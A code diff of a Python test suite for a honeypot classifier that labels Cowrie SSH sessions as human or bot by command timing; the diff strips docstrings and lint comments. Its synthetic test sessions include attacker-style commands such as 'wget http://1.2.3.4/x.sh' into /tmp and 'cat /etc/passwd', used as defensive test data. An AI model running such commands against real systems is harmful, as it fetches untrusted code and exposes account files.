@@ -1,23 +1,4 @@
 #!/usr/bin/env python3
-"""test_classify_vote.py - checks of live_classify.py with the frozen hard-vote Model E
-(PREREG_AMENDMENT_2) and, as a regression check, with the frozen Model A3.
-
-Run from ~/deception-framework:   python3 orchestrator/tests/test_classify_vote.py
-(also collected by pytest). Reads only; writes temporary config files in /tmp.
-
-  1  E loads: hard vote, 3 voters, A3 features, no login time, no TTY, same k as A3,
-     SHA-256 = the one written by 16_ensemble_v2.py fit (reports/v2/ensemble/model_E.json)
-  2  a wrong SHA-256 in the config stops the classifier; a k other than the frozen k stops it
-  3  fewer than k input lines -> Uncertain, no score
-  4  synthetic sessions: live verdict = E.predict; live p_human = share of Human votes
-     counted member by member (an independent path from transform)
-  5  p_human is in {0, 1/3, 2/3, 1}; Human exactly when p_human >= 2/3 (theta 0.5)
-  6  the login time does not change E's result (E has no login feature)
-  7  real replay: fresh participants and red-team bot from the raw Cowrie log ->
-     same E label and vote share as 16_ensemble_v2.py score-humans, same A3 label
-  8  A3 unchanged: verdict = A3.predict, p_human = predict_proba (old behaviour)
-  9  theta other than 0.5: Human only when p_human >= theta
-"""
 import glob
 import importlib.util
 import json
@@ -33,7 +14,7 @@ TESTS = os.path.dirname(os.path.abspath(__file__))
 ORCH = os.path.dirname(TESTS)
 ROOT = os.path.dirname(ORCH)
 sys.path.insert(0, ORCH)
-import live_classify as lc  # noqa: E402
+import live_classify as lc
 
 A3 = ["log_gap_median", "gap_cv", "log_max_rate"]
 E_PATH, A3_PATH = "models/model_E_v2.joblib", "models/model_A3_v2.joblib"
@@ -70,7 +51,6 @@ def make(model, sha, theta=0.5, k=None):
 
 
 def synthetic(n=400):
-    """Sessions with gaps from milliseconds to a minute (bot-like and human-like)."""
     cmds = ["uname -a", "id", "ls -la", "cat /etc/passwd", "ps aux", "w", "df -h",
             "cd /tmp && wget http://1.2.3.4/x.sh", "cat /proc/cpuinfo | grep name | wc -l"]
     out = []
@@ -91,12 +71,10 @@ def features(c, ev):
 
 
 def manual_share(clf, X):
-    """Human votes counted from each fitted member separately."""
     votes = [clf.classes_[int(est.predict(X)[0])] for est in clf.estimators_]
     return sum(v == lc.HUMAN for v in votes) / len(votes)
 
 
-# ---------------------------------------------------------------- tests
 def test_1_loads_E():
     c = make(E_PATH, e_sha())
     m = c.json_model
@@ -214,7 +192,7 @@ if __name__ == "__main__":
         try:
             f()
             print(f"PASS  {n}")
-        except Exception as err:  # noqa: BLE001
+        except Exception as err:
             failed += 1
             print(f"FAIL  {n}: {type(err).__name__}: {err}")
     print(f"{len(tests) - failed} passed, {failed} failed")
